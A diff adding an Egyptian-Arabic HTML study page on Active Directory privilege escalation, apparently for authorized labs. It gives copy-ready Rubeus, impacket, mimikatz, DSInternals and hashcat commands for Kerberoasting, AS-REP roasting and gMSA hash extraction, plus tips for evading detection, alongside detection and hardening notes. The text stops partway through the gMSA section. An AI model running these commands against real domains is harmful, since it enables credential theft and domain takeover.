@@ -1,0 +1,414 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>AD Privilege Escalation | نوتات AD</title>
+<meta name="description" content="ترفع صلاحياتك جوه الدومين: Kerberoasting و AS-REP و gMSA و dMSA و LAPS و Shadow Credentials و GPO.">
+<link rel="alternate" hreflang="en" href="en/AD-Privilege-Escalation.html">
+<meta property="og:type" content="website">
+<meta property="og:title" content="AD Privilege Escalation | نوتات AD">
+<meta property="og:description" content="ترفع صلاحياتك جوه الدومين: Kerberoasting و AS-REP و gMSA و dMSA و LAPS و Shadow Credentials و GPO.">
+<meta property="og:url" content="https://f0xk3y.github.io/AD-Notes/AD-Privilege-Escalation.html">
+<meta property="og:image" content="https://f0xk3y.github.io/AD-Notes/docs/share.png">
+<meta property="og:image:width" content="1200">
+<meta property="og:image:height" content="630">
+<meta name="twitter:card" content="summary_large_image">
+<link rel="icon" href="assets/icon.svg" type="image/svg+xml">
+<link rel="stylesheet" href="assets/site.css">
+<script>try{var t=localStorage.getItem('theme');if(t)document.documentElement.dataset.theme=t}catch(e){}</script>
+</head>
+<body class="note" data-base="" data-ui="{&quot;lang&quot;:&quot;ar&quot;,&quot;copied&quot;:&quot;اتنسخ&quot;,&quot;copyFail&quot;:&quot;انسخ يدوي&quot;,&quot;none&quot;:&quot;مفيش نتايج لـ «{q}». جرّب كلمة أقصر أو الاسم الإنجليزي.&quot;,&quot;other&quot;:&quot;دوّر في النسخة الإنجليزي&quot;,&quot;count&quot;:&quot;{n} نتيجة&quot;,&quot;first&quot;:&quot;أول {m} من {n} نتيجة&quot;,&quot;fail&quot;:&quot;ملف البحث متحمّلش. اتأكد إن فولدر assets جنب الصفحة.&quot;}">
+<svg class="sprite" aria-hidden="true"><symbol id="i-git" viewBox="0 0 16 16"><path fill="currentColor" d="M8 0a8 8 0 0 0-2.53 15.59c.4.07.55-.17.55-.38l-.01-1.49c-2.01.37-2.53-.49-2.69-.94-.09-.23-.48-.94-.82-1.13-.28-.15-.68-.52-.01-.53.63-.01 1.08.58 1.23.82.72 1.21 1.87.87 2.33.66.07-.52.28-.87.51-1.07-1.78-.2-3.64-.89-3.64-3.95 0-.87.31-1.59.82-2.15-.08-.2-.36-1.02.08-2.12 0 0 .67-.21 2.2.82a7.6 7.6 0 0 1 4 0c1.53-1.04 2.2-.82 2.2-.82.44 1.1.16 1.92.08 2.12.51.56.82 1.27.82 2.15 0 3.07-1.87 3.75-3.65 3.95.29.25.54.73.54 1.48l-.01 2.2c0 .21.15.46.55.38A8 8 0 0 0 8 0Z"/></symbol>
+<symbol id="i-search" viewBox="0 0 20 20"><path fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" d="M13.5 13.5 18 18M8.5 15a6.5 6.5 0 1 0 0-13 6.5 6.5 0 0 0 0 13Z"/></symbol>
+<symbol id="i-menu" viewBox="0 0 20 20"><path fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" d="M2 5h16M2 10h16M2 15h16"/></symbol>
+<symbol id="i-theme" viewBox="0 0 20 20"><circle cx="10" cy="10" r="7" fill="none" stroke="currentColor" stroke-width="2"/><path fill="currentColor" d="M10 3a7 7 0 0 1 0 14Z"/></symbol></svg>
+<a class="skip" href="#main">روح للمحتوى</a>
+<header class="bar">
+<button type="button" class="ib menu" aria-expanded="false" aria-controls="nav"><svg aria-hidden="true"><use href="#i-menu"/></svg><span>المحتويات</span></button>
+<a class="brand" href="index.html">نوتات AD</a>
+<button type="button" class="ib find" aria-haspopup="dialog"><svg aria-hidden="true"><use href="#i-search"/></svg><span>ابحث في النوتات</span><kbd>/</kbd></button>
+<button type="button" class="ib theme" aria-label="غيّر الوضع الفاتح أو الغامق" title="غيّر الوضع الفاتح أو الغامق"><svg aria-hidden="true"><use href="#i-theme"/></svg></button>
+<a class="lang" href="en/AD-Privilege-Escalation.html" lang="en" hreflang="en">English</a>
+</header>
+<div class="layout">
+<nav id="nav" aria-label="النوتات والأقسام"><ol class="path"><li class="band b1"><span class="held">معاك يوزر عادي</span><ol><li><a class="stop" href="AD-Enumeration-Cheatsheet.html" dir="ltr">Enumeration</a></li><li><a class="stop" href="Windows-Local-PrivEsc.html" dir="ltr">Windows Local PrivEsc</a></li><li class="cur"><a class="stop" href="AD-Privilege-Escalation.html" aria-current="page" dir="ltr">AD Privilege Escalation</a><ol class="toc"><li><a href="#AD-Privilege-Escalation-s2">مفتاح OPSEC</a></li><li><a href="#AD-Privilege-Escalation-s3">1. Kerberoasting</a><ol><li><a href="#AD-Privilege-Escalation-s4">الفكرة</a></li><li><a href="#AD-Privilege-Escalation-s5">1.1 دوّر على حسابات الخدمة (SPN)</a></li><li><a href="#AD-Privilege-Escalation-s6">1.2 اطلب الـ hash — Rubeus</a></li><li><a href="#AD-Privilege-Escalation-s7">1.3 طرق تانية لطلب الـ hash</a></li><li><a href="#AD-Privilege-Escalation-s8">1.4 اكسر الـ hash offline</a></li></ol></li><li><a href="#AD-Privilege-Escalation-s9">2. AS-REP Roasting</a><ol><li><a href="#AD-Privilege-Escalation-s10">الفكرة</a></li><li><a href="#AD-Privilege-Escalation-s11">2.1 دوّر على الحسابات اللي Pre-Auth مقفول فيها</a></li><li><a href="#AD-Privilege-Escalation-s12">2.2 اطلب الـ hash</a></li><li><a href="#AD-Privilege-Escalation-s13">2.3 التصعيد: اقفل Pre-Auth لحساب إنت متحكم فيه (Targeted)</a></li><li><a href="#AD-Privilege-Escalation-s14">2.4 اكسر الـ hash</a></li></ol></li><li><a href="#AD-Privilege-Escalation-s15">3. gMSA (Group Managed Service Account)</a><ol><li><a href="#AD-Privilege-Escalation-s16">الفكرة</a></li><li><a href="#AD-Privilege-Escalation-s17">3.1 الاكتشاف</a></li><li><a href="#AD-Privilege-Escalation-s18">3.2 اقرا الـ blob واحسب الـ hash</a></li><li><a href="#AD-Privilege-Escalation-s19">3.3 Pass-the-Hash</a></li><li><a href="#AD-Privilege-Escalation-s20">3.4 أدوات بديلة (Linux)</a></li></ol></li><li><a href="#AD-Privilege-Escalation-s21">4. dMSA / BadSuccessor (CVE-2025)</a><ol><li><a href="#AD-Privilege-Escalation-s22">الفكرة</a></li><li><a href="#AD-Privilege-Escalation-s23">4.1 دوّر على OU معاها CreateChild</a></li><li><a href="#AD-Privilege-Escalation-s24">4.2 اعمل dMSA موجّه بـ SharpSuccessor</a></li><li><a href="#AD-Privilege-Escalation-s25">4.3 اطلب الـ TGT بـ Rubeus</a></li><li><a href="#AD-Privilege-Escalation-s26">4.4 بعد الباتش (12 أغسطس 2025)</a></li></ol></li><li><a href="#AD-Privilege-Escalation-s27">5. LAPS (Local Administrator Password Solution)</a><ol><li><a href="#AD-Privilege-Escalation-s28">الفكرة</a></li><li><a href="#AD-Privilege-Escalation-s29">أنواع LAPS</a></li><li><a href="#AD-Privilege-Escalation-s30">5.1 الاكتشاف</a></li><li><a href="#AD-Privilege-Escalation-s31">5.2 اقرا الباسورد</a></li><li><a href="#AD-Privilege-Escalation-s32">5.3 ادخل بالباسورد</a></li></ol></li><li><a href="#AD-Privilege-Escalation-s33">6. Shadow Credentials (msDS-KeyCredentialLink)</a><ol><li><a href="#AD-Privilege-Escalation-s34">الفكرة</a></li><li><a href="#AD-Privilege-Escalation-s35">المتطلبات</a></li><li><a href="#AD-Privilege-Escalation-s36">6.1 Windows (Whisker + Rubeus)</a></li><li><a href="#AD-Privilege-Escalation-s37">6.2 استهداف جهاز (Computer Object) + S4U</a></li><li><a href="#AD-Privilege-Escalation-s38">6.3 Linux (Certipy)</a></li></ol></li><li><a href="#AD-Privilege-Escalation-s39">7. GPO Abuse عن طريق AD Sites</a><ol><li><a href="#AD-Privilege-Escalation-s40">الفكرة</a></li><li><a href="#AD-Privilege-Escalation-s41">7.1 الاكتشاف</a></li><li><a href="#AD-Privilege-Escalation-s42">7.2 الاستغلال — SharpGPOAbuse</a></li></ol></li><li><a href="#AD-Privilege-Escalation-s43">8. WMI Filters Abuse</a><ol><li><a href="#AD-Privilege-Escalation-s44">الفكرة</a></li><li><a href="#AD-Privilege-Escalation-s45">8.1 الاكتشاف</a></li><li><a href="#AD-Privilege-Escalation-s46">8.2 التعديل</a></li></ol></li><li><a href="#AD-Privilege-Escalation-s47">9. GPO Abuse – GPOddity (NTLM Relay + gPCFileSysPath)</a><ol><li><a href="#AD-Privilege-Escalation-s48">الفكرة</a></li><li><a href="#AD-Privilege-Escalation-s49">9.1 تعديل مباشر للـ GPO (GenericAll) — مثال AppLocker</a></li></ol></li><li><a href="#AD-Privilege-Escalation-s50">المراجع</a></li></ol></li></ol></li><li class="band b2"><span class="held">إنت أدمن على جهاز</span><ol><li><a class="stop" href="AD-Lateral-Movement.html" dir="ltr">Lateral Movement</a></li><li><a class="stop" href="AD-Credential-Dumping.html" dir="ltr">Credential Dumping</a></li><li><a class="stop" href="AD-Kerberos-Delegation.html" dir="ltr">Kerberos Delegation</a></li></ol></li><li class="band b3"><span class="held">إنت Domain Admin</span><ol><li><a class="stop" href="AD-Domain-Persistence.html" dir="ltr">Domain Persistence</a></li><li><a class="stop" href="AD-Trusts-Cross-Forest.html" dir="ltr">Trusts and Cross-Forest</a></li></ol></li><li class="band b0"><span class="held">في أي مرحلة</span><ol><li><a class="stop" href="AD-Operational-Tips.html" dir="ltr">Operational Tips</a></li></ol></li></ol></nav>
+<main id="main" tabindex="-1"><article class="prose">
+<h1 id="AD-Privilege-Escalation-s1">Active Directory – Privilege Escalation</h1>
+<p class="need b1"><span>محتاج تبدأ وإنت:</span> معاك يوزر عادي</p>
+
+<blockquote>
+<p class="k k-intro">نوتة تصعيد الصلاحيات في Active Directory‏:‏ هجمات Kerberos roasting‏،‏ استغلال حسابات الخدمة المُدارة (gMSA / dMSA)‏،‏ LAPS‏،‏ Shadow Credentials‏،‏ واستغلال الـ GPO عن طريق الـ Sites والـ WMI Filters و GPOddity‏.‏ كل تقنية معاها شرح بالعربي‏،‏ الأوامر‏،‏ الأدوات (بادج GitHub)‏،‏ وتقييم OPSEC‏.‏</p>
+<p class="k k-warn">للاستخدام في اللابات والاختبارات المصرّح بيها فقط‏.‏</p>
+</blockquote>
+<h3 id="AD-Privilege-Escalation-s2">مفتاح OPSEC <a class="anchor" href="#AD-Privilege-Escalation-s2" aria-label="لينك القسم ده">#</a></h3>
+<div class="table" tabindex="0"><table><thead><tr>
+<th>الرمز</th>
+<th>المعنى</th>
+</tr>
+</thead><tbody><tr>
+<td><span class="sig low" role="img" aria-label="هادي"></span></td>
+<td>هادي — صعب الكشف</td>
+</tr>
+<tr>
+<td><span class="sig med" role="img" aria-label="متوسط"></span></td>
+<td>متوسط — ممكن يتسجّل</td>
+</tr>
+<tr>
+<td><span class="sig high" role="img" aria-label="صاخب"></span></td>
+<td>صاخب — بيتكشف بسهولة (MDI / SIEM)</td>
+</tr>
+</tbody></table></div>
+<h2 id="AD-Privilege-Escalation-s3"><span class="num">1‏.‏</span> Kerberoasting <a class="anchor" href="#AD-Privilege-Escalation-s3" aria-label="لينك القسم ده">#</a></h2>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/GhostPack/Rubeus"><svg aria-hidden="true"><use href="#i-git"/></svg>GhostPack/Rubeus</a>
+<a class="tool" dir="ltr" href="https://github.com/fortra/impacket"><svg aria-hidden="true"><use href="#i-git"/></svg>fortra/impacket</a>
+<a class="tool" dir="ltr" href="https://github.com/nidem/kerberoast"><svg aria-hidden="true"><use href="#i-git"/></svg>nidem/kerberoast</a></p>
+<h3 id="AD-Privilege-Escalation-s4">الفكرة <a class="anchor" href="#AD-Privilege-Escalation-s4" aria-label="لينك القسم ده">#</a></h3>
+<p>أي يوزر في الدومين يقدر يطلب <strong>Service Ticket (TGS)</strong> لأي خدمة ليها <strong>SPN</strong>‏.‏ الجزء بتاع الخدمة في الـ TGS <strong>بيتشفّر بالـ NTLM hash بتاع حساب الخدمة</strong>‏.‏ يعني تقدر تطلب تذكرة لحساب خدمة‏،‏ تطلّعها‏،‏ وتكسر الـ hash <strong>offline</strong> عشان تجيب باسورد الحساب الصريح‏.‏ حسابات الخدمة غالبًا باسووردها قديمة وضعيفة وصلاحياتها عالية ‏←‏ مكسب كبير‏.‏</p>
+<h3 id="AD-Privilege-Escalation-s5">1.1 دوّر على حسابات الخدمة (SPN) <a class="anchor" href="#AD-Privilege-Escalation-s5" aria-label="لينك القسم ده">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+Get-ADUser -Filter {ServicePrincipalName -ne &quot;$null&quot;} -Properties ServicePrincipalName
+
+<span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-DomainUser -SPN | select samaccountname, serviceprincipalname
+Get-NetUser -SPN</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> بندوّر على حسابات اليوزرز اللي ليها <code>ServicePrincipalName</code> متسجّل — دي الـ Kerberoastable accounts‏.‏</p>
+<h3 id="AD-Privilege-Escalation-s6">1.2 اطلب الـ hash — Rubeus <a class="anchor" href="#AD-Privilege-Escalation-s6" aria-label="لينك القسم ده">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">إحصائيات بس (أنهي accounts وأنهي encryption)</bdi></span>
+Rubeus.exe kerberoast /stats
+
+<span class="c"># <bdi dir="rtl">حساب معيّن</bdi></span>
+Rubeus.exe kerberoast /user:svcadmin /simple
+
+<span class="c"># <bdi dir="rtl">OPSEC: بس الحسابات اللي بتدعم RC4 (عشان ما تعملش encryption downgrade يكشفه MDI)</bdi></span>
+Rubeus.exe kerberoast /stats /rc4opsec
+Rubeus.exe kerberoast /user:svcadmin /simple /rc4opsec
+
+<span class="c"># <bdi dir="rtl">كله لملف</bdi></span>
+Rubeus.exe kerberoast /rc4opsec /outfile:hashes.txt
+
+<span class="c"># <bdi dir="rtl">عن طريق Loader (in-memory)</bdi></span>
+Loader.exe -path Rubeus.exe -args kerberoast /user:USERNAME /simple /rc4opsec /outfile:hashes.txt</code></pre></div>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig med" role="img" aria-label="متوسط"></span> لو طلبت تذكرة بـ <strong>RC4 (0x17)</strong> لحساب بيدعم AES = <strong>encryption downgrade</strong>‏،‏ و MDI بيكشفه‏.‏ استخدم <code>/rc4opsec</code> اللي بيستهدف بس الحسابات اللي <strong>أصلًا</strong> مش بتدعم AES ‏←‏ مفيش downgrade‏.‏</p>
+<h3 id="AD-Privilege-Escalation-s7">1.3 طرق تانية لطلب الـ hash <a class="anchor" href="#AD-Privilege-Escalation-s7" aria-label="لينك القسم ده">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">Native .NET (من غير أدوات)</bdi></span>
+Add-Type -AssemblyName System.IdentityModel
+New-Object System.IdentityModel.Tokens.KerberosRequestorSecurityToken -ArgumentList &quot;MSSQLSvc/msp-sqlreport.msp.local&quot;
+
+<span class="c"># <bdi dir="rtl">mimikatz — يصدّر التذاكر من الذاكرة</bdi></span>
+Invoke-Mimikatz -Command '&quot;kerberos::list /export&quot;'
+klist</code></pre></div>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">impacket من Linux</bdi></span>
+GetUserSPNs.py wargrey.mon/grey:'digi@123' -dc-ip 192.168.1.50 -request</code></pre></div>
+<h3 id="AD-Privilege-Escalation-s8">1.4 اكسر الـ hash offline <a class="anchor" href="#AD-Privilege-Escalation-s8" aria-label="لينك القسم ده">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">hashcat (mode 13100 لـ TGS-REP)</bdi></span>
+hashcat.exe -m 13100 hashes.txt rockyou.txt
+
+<span class="c"># <bdi dir="ltr">John</bdi></span>
+john --wordlist=words.txt hashgrey.txt</code></pre></div>
+<p class="k k-note"><strong>mode 13100</strong> هو الـ Kerberoast (TGS-REP)‏.‏ لو الحساب AES هيبقى 19600/19700 وأصعب بكتير في الكسر‏.‏</p>
+<blockquote>
+<p class="k k-tip"><strong>AS-requested Service Tickets‏:‏</strong> فيه طريقة أحدث لطلب TGS من غير ما تحتاج TGT صالح — اقرا بحث Semperis في المراجع‏.‏</p>
+</blockquote>
+<p class="k k-defend"><strong>الكشف والحماية (من الكورس)‏:‏</strong></p>
+<ul>
+<li><strong>Event 4769</strong> (طلب TGS) مع فلترة‏:‏ Service Name مش <code>krbtgt</code> ومش بينتهي بـ <code>$</code> (مش حساب جهاز)‏،‏ Account Name مش <code>machine@domain</code>‏،‏ والـ <strong>Ticket Encryption Type = <code>0x17</code></strong> (RC4)‏.‏ كتير من الطلبات دي من يوزر واحد في وقت قصير = Kerberoast‏.‏</li>
+<li><strong>الحماية‏:‏</strong> باسوردات حسابات الخدمة <strong>أطول من 35 حرف</strong> وعشوائية‏،‏ أو استخدم <strong>gMSA</strong> (باسورد 240 byte بيتغيّر لوحده)‏،‏ وفعّل AES فقط على الحسابات‏.‏</li>
+</ul>
+<h2 id="AD-Privilege-Escalation-s9"><span class="num">2‏.‏</span> AS-REP Roasting <a class="anchor" href="#AD-Privilege-Escalation-s9" aria-label="لينك القسم ده">#</a></h2>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/GhostPack/Rubeus"><svg aria-hidden="true"><use href="#i-git"/></svg>GhostPack/Rubeus</a>
+<a class="tool" dir="ltr" href="https://github.com/HarmJ0y/ASREPRoast"><svg aria-hidden="true"><use href="#i-git"/></svg>HarmJ0y/ASREPRoast</a>
+<a class="tool" dir="ltr" href="https://github.com/fortra/impacket"><svg aria-hidden="true"><use href="#i-git"/></svg>fortra/impacket</a></p>
+<h3 id="AD-Privilege-Escalation-s10">الفكرة <a class="anchor" href="#AD-Privilege-Escalation-s10" aria-label="لينك القسم ده">#</a></h3>
+<p>عادي الـ Kerberos بيطلب <strong>Pre-Authentication</strong>‏:‏ اليوزر بيشفّر timestamp بالـ hash بتاعه ويبعته‏،‏ والـ DC بيتأكد قبل ما يرجّع الـ TGT‏.‏ <strong>لو يوزر عنده خاصية &quot;Do not require Kerberos preauthentication&quot; مفعّلة</strong>‏،‏ أي حد يقدر يطلب AS-REP للحساب ده‏،‏ والجزء المشفّر في الرد <strong>بيتشفّر بالـ hash بتاع اليوزر</strong> ‏←‏ تكسره offline = باسورد اليوزر‏.‏</p>
+<h3 id="AD-Privilege-Escalation-s11">2.1 دوّر على الحسابات اللي Pre-Auth مقفول فيها <a class="anchor" href="#AD-Privilege-Escalation-s11" aria-label="لينك القسم ده">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView / AD Module</bdi></span>
+Get-DomainUser -PreauthNotRequired -Verbose
+Get-NetUser -PreauthNotRequired
+Get-ADUser -Filter {DoesNotRequirePreAuth -eq $True}</code></pre></div>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">PowerShell خام (DirectorySearcher) — UAC flag 4194304 = DONT_REQ_PREAUTH</bdi></span>
+$strFilter = &quot;(&amp;(objectCategory=User)(userAccountControl:1.2.840.113556.1.4.803:=4194304))&quot;
+$objDomain = New-Object System.DirectoryServices.DirectoryEntry
+$objSearcher = New-Object System.DirectoryServices.DirectorySearcher
+$objSearcher.SearchRoot = $objDomain
+$objSearcher.Filter = $strFilter
+$objSearcher.PropertiesToLoad.Add(&quot;name&quot;) | Out-Null
+$objSearcher.FindAll() | Format-Table</code></pre></div>
+<h3 id="AD-Privilege-Escalation-s12">2.2 اطلب الـ hash <a class="anchor" href="#AD-Privilege-Escalation-s12" aria-label="لينك القسم ده">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">ASREPRoast module</bdi></span>
+Get-ASREPHash -UserName VPN1user -Verbose
+Invoke-ASREPRoast -Verbose
+Invoke-ASREPRoast -Domain wargrey.mon -Server 192.168.1.50 | select -expand Hash
+
+<span class="c"># <bdi dir="ltr">Rubeus</bdi></span>
+Rubeus.exe asreproast /user:USERNAME /format:hashcat /nowrap /outfile:asrephashes.txt</code></pre></div>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">impacket من Linux (من غير credentials، بـ userlist)</bdi></span>
+GetNPUsers.py wargrey.mon/ -usersfile users.txt -dc-ip 192.168.1.50</code></pre></div>
+<h3 id="AD-Privilege-Escalation-s13">2.3 التصعيد‏:‏ اقفل Pre-Auth لحساب إنت متحكم فيه (Targeted) <a class="anchor" href="#AD-Privilege-Escalation-s13" aria-label="لينك القسم ده">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">لو معاك WriteProperty على اليوزر، فعّل الـ flag بالـ XOR بعدين ارجّعه</bdi></span>
+Set-DomainObject -Identity Control1User -XOR @{useraccountcontrol=4194304} -Verbose
+Get-DomainUser -PreauthNotRequired -Verbose</code></pre></div>
+<p class="k k-note"><strong>ليه مفيد؟</strong> لو لقيت ACL زي <code>WriteProperty</code> على يوزر معاه RDP مثلًا‏،‏ تقدر تقفل الـ Pre-Auth بتاعه مؤقتًا‏،‏ تكسر باسورده‏،‏ وترجّع الـ flag زي ما كان‏.‏</p>
+<h3 id="AD-Privilege-Escalation-s14">2.4 اكسر الـ hash <a class="anchor" href="#AD-Privilege-Escalation-s14" aria-label="لينك القسم ده">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">hashcat (mode 18200 لـ AS-REP)</bdi></span>
+hashcat -m 18200 asrep.txt rockyou.txt
+
+<span class="c"># <bdi dir="ltr">John</bdi></span>
+john --wordlist=10k-worst-pass.txt asrephashes.txt</code></pre></div>
+<blockquote>
+<p class="k k-tip"><strong>من PCAP‏:‏</strong> لو معاك traffic متسجّل‏،‏ <code>tshark -r file.pcap -T pdml &gt; out.pdml</code> بعدين <code>krbpa2john.py</code> (من John Jumbo) بيطلّع الـ AS-REP hash‏.‏</p>
+</blockquote>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig med" role="img" aria-label="متوسط"></span> طلب الـ AS-REP بيتسجّل (Event 4768)‏.‏ الـ targeted تعديل الـ UAC flag = تعديل ملحوظ‏،‏ رجّعه بعد الكسر‏.‏</p>
+<blockquote>
+<p class="k k-lab"><strong>سيناريو من GOAD (writeup‏:‏ mayfly)‏:‏</strong> من Linux من غير أي credentials‏،‏ بليستة يوزرز طلّعناها من الـ null session / الـ OSINT‏:‏ <code>GetNPUsers.py north.sevenkingdoms.local/ -no-pass -usersfile users.txt -format hashcat</code> ‏←‏ <strong><code>brandon.stark</code></strong> Pre-Auth مقفول عنده ‏←‏ <code>$krb5asrep$23$brandon.stark@...</code> ‏←‏ <code>hashcat -m 18200 hash.txt rockyou.txt</code> ‏←‏ الباسورد ‏←‏ أول domain user معانا‏.‏</p>
+</blockquote>
+<h2 id="AD-Privilege-Escalation-s15"><span class="num">3‏.‏</span> gMSA (Group Managed Service Account) <a class="anchor" href="#AD-Privilege-Escalation-s15" aria-label="لينك القسم ده">#</a></h2>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/MichaelGrafnetter/DSInternals"><svg aria-hidden="true"><use href="#i-git"/></svg>MichaelGrafnetter/DSInternals</a>
+<a class="tool" dir="ltr" href="https://github.com/micahvandeusen/gMSADumper"><svg aria-hidden="true"><use href="#i-git"/></svg>micahvandeusen/gMSADumper</a>
+<a class="tool" dir="ltr" href="https://github.com/rvazarkar/GMSAPasswordReader"><svg aria-hidden="true"><use href="#i-git"/></svg>rvazarkar/GMSAPasswordReader</a>
+<a class="tool" dir="ltr" href="https://github.com/Pennyw0rth/NetExec"><svg aria-hidden="true"><use href="#i-git"/></svg>Pennyw0rth/NetExec</a></p>
+<h3 id="AD-Privilege-Escalation-s16">الفكرة <a class="anchor" href="#AD-Privilege-Escalation-s16" aria-label="لينك القسم ده">#</a></h3>
+<p>الـ <strong>gMSA</strong> حساب خدمة بيدير AD باسورده تلقائيًا (باسورد عشوائي 256 بايت بيتغيّر كل 30 يوم)‏.‏ ميزته الأمنية‏:‏ <strong>بس الـ principals المحددين في خاصية <code>PrincipalsAllowedToRetrieveManagedPassword</code> (أو <code>msDS-GroupMSAMembership</code>) يقدروا يقروا الباسورد</strong> — حتى الأدمن مايقدرش من غير الصلاحية دي‏.‏ بيحمي من Kerberoasting (الباسورد معقّد)‏.‏ <strong>الاستغلال‏:‏</strong> لو قدرت تتحكم في principal معاه صلاحية القراءة ‏←‏ تقرا الـ blob وتحسب الـ NT hash وتعمل Pass-the-Hash‏.‏</p>
+<figure class="diagram" dir="ltr"><pre class="mermaid" dir="ltr">flowchart LR
+    A[اكتشف حسابات gMSA&lt;br/&gt;objectClass msDS-GroupManagedServiceAccount] --&gt; B[مين يقدر يقرا الباسورد؟&lt;br/&gt;PrincipalsAllowedToRetrieveManagedPassword]
+    B --&gt; C[اخترق واحد من الـ principals دول]
+    C --&gt; D[اقرا msDS-ManagedPassword blob]
+    D --&gt; E[احسب NT hash بـ DSInternals]
+    E --&gt; F[Pass-the-Hash]</pre></figure>
+<h3 id="AD-Privilege-Escalation-s17">3.1 الاكتشاف <a class="anchor" href="#AD-Privilege-Escalation-s17" aria-label="لينك القسم ده">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">كل حسابات الـ gMSA</bdi></span>
+Get-ADServiceAccount -Filter *
+
+<span class="c"># <bdi dir="rtl">مين يقدر يقرا الباسورد</bdi></span>
+Get-ADServiceAccount -Identity gmsaDragon -Properties * | select PrincipalsAllowedToRetrieveManagedPassword</code></pre></div>
+<figure><img src="images/20.png" alt="PrincipalsAllowedToRetrieveManagedPassword" width="829" height="184" loading="lazy" decoding="async"><figcaption>الخاصية بتبيّن إن جروب/جهاز معيّن (هنا <code>CN=BRAAVOS</code>) هو اللي مسموح له يقرا باسورد الـ gMSA — ده الهدف اللي لازم تتحكم فيه‏.‏</figcaption></figure>
+<h3 id="AD-Privilege-Escalation-s18">3.2 اقرا الـ blob واحسب الـ hash <a class="anchor" href="#AD-Privilege-Escalation-s18" aria-label="لينك القسم ده">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">اقرا الـ blob (لازم تكون principal مسموح له)</bdi></span>
+$Passwordblob = (Get-ADServiceAccount -Identity gmsaDragon -Properties msDs-ManagedPassword).'msDS-ManagedPassword'</code></pre></div>
+<figure><img src="images/21.png" alt="قراءة الـ msDS-ManagedPassword blob" width="1274" height="236" loading="lazy" decoding="async"><figcaption>الـ blob بيترجع في صورة binary (MSDS-MANAGEDPASSWORD_BLOB) — مش قابل للقراءة مباشرةً‏،‏ محتاج فكّ‏.‏</figcaption></figure>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">فكّ الـ blob واحسب الـ NT hash بـ DSInternals</bdi></span>
+Import-Module C:\AD\Tools\DSInternals\DSInternals.psd1
+$decodedpwd = ConvertFrom-ADManagedPasswordBlob $Passwordblob
+ConvertTo-NTHash -Password $decodedpwd.SecureCurrentPassword
+<span class="c"># <bdi dir="rtl">أو احسب Kerberos keys</bdi></span>
+ConvertTo-KerberosKey -Password $decodedpwd.SecureCurrentPassword -Salt US.TECHCORP.LOCALhostjumpone.us.techcorp.local</code></pre></div>
+<figure><img src="images/22.png" alt="DSInternals – حساب الـ NT hash" width="1112" height="109" loading="lazy" decoding="async"><figcaption><code>ConvertFrom-ADManagedPasswordBlob</code> فكّ الـ blob‏،‏ و <code>ConvertTo-NTHash</code> طلّع الـ NT hash النهائي‏.‏</figcaption></figure>
+<h3 id="AD-Privilege-Escalation-s19">3.3 Pass-the-Hash <a class="anchor" href="#AD-Privilege-Escalation-s19" aria-label="لينك القسم ده">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>mimikatz # sekurlsa::pth /user:gmsaDragon /domain:essos.local /ntlm:&lt;NTLM_HASH&gt; /run:cmd.exe</code></pre></div>
+<figure><img src="images/23.png" alt="mimikatz sekurlsa::pth بالـ gMSA hash" width="1003" height="410" loading="lazy" decoding="async"><figcaption>الـ PTH نجح بالـ hash بتاع الـ gMSA — دلوقتي عندك session بصلاحيات حساب الخدمة‏.‏</figcaption></figure>
+<h3 id="AD-Privilege-Escalation-s20">3.4 أدوات بديلة (Linux) <a class="anchor" href="#AD-Privilege-Escalation-s20" aria-label="لينك القسم ده">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">NetExec</bdi></span>
+netexec ldap 10.10.10.10 -u user -p pass --gmsa
+<span class="c"># <bdi dir="ltr">gMSADumper</bdi></span>
+python3 gMSADumper.py -u User -p Password1 -d domain.local
+<span class="c"># <bdi dir="ltr">bloodyAD</bdi></span>
